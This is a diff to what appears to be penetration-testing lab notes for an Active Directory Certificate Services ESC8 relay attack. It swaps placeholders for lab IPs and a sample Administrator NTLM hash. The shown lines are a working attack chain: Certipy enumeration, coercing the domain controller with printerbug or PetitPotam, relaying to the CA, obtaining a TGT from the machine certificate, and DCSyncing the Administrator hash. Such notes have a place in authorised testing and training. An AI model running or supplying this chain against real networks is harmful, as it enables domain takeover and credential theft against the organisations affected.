@@ -23,7 +23,7 @@ Exploit AD CS misconfigurations (specifically ESC8) to relay coerced machine acc
 
 ```bash
 # Enumerate AD CS for vulnerable templates and ESC8 (Certipy)
-certipy find -u username@domain.local -p 'Password123' -dc-ip <DC_IP> -vulnerable -stdout
+certipy find -u username@domain.local -p 'Password123' -dc-ip 172.16.5.5 -vulnerable -stdout
 
 # Look for:
 # "Web Enrollment: Enabled" (HTTP)
@@ -100,10 +100,10 @@ sudo impacket-ntlmrelayx -t http://<CA_SERVER_IP>/certsrv/certfnsh.asp \
 **Terminal 2: Coerce Authentication**
 ```bash
 # Force the DC to authenticate to your attacker IP via the Printer Bug
-python3 printerbug.py DOMAIN.LOCAL/username:"Password123"@<DC_IP> <ATTACKER_IP>
+python3 printerbug.py DOMAIN.LOCAL/username:"Password123"@172.16.5.5 172.16.5.200
 
 # Alternative: PetitPotam (if Print Spooler is disabled)
-python3 PetitPotam.py <ATTACKER_IP> <DC_IP> -u username -p 'Password123'
+python3 PetitPotam.py 172.16.5.200 172.16.5.5 -u username -p 'Password123'
 ```
 
 > [!WARNING]  
@@ -137,7 +137,7 @@ pip3 install -r requirements.txt
 pip3 install -I git+https://github.com/wbond/oscrypto.git
 
 # 2. Request TGT using the machine certificate
-python3 gettgtpkinit.py -cert-pfx ../DC01\$.pfx -dc-ip <DC_IP> 'domain.local/dc01$' /tmp/dc.ccache
+python3 gettgtpkinit.py -cert-pfx ../DC01\$.pfx -dc-ip 172.16.5.5 'domain.local/dc01$' /tmp/dc.ccache
 
 # 3. Export the ticket to your environment
 export KRB5CCNAME=/tmp/dc.ccache
@@ -156,11 +156,11 @@ klist
 ### EXPLOIT
 ```bash
 # DCSync the Administrator hash using Kerberos authentication (-k -no-pass)
-impacket-secretsdump -k -no-pass -dc-ip <DC_IP> -just-dc-user Administrator \
+impacket-secretsdump -k -no-pass -dc-ip 172.16.5.5 -just-dc-user Administrator \
     'DOMAIN.LOCAL/DC01$'@DC01.DOMAIN.LOCAL
 
 # Expected Output:
-# Administrator:500:aad3b435b51404eeaad3b435b51404ee:<NTLM_HASH>:::
+# Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
 ```
 
 ### NEXT
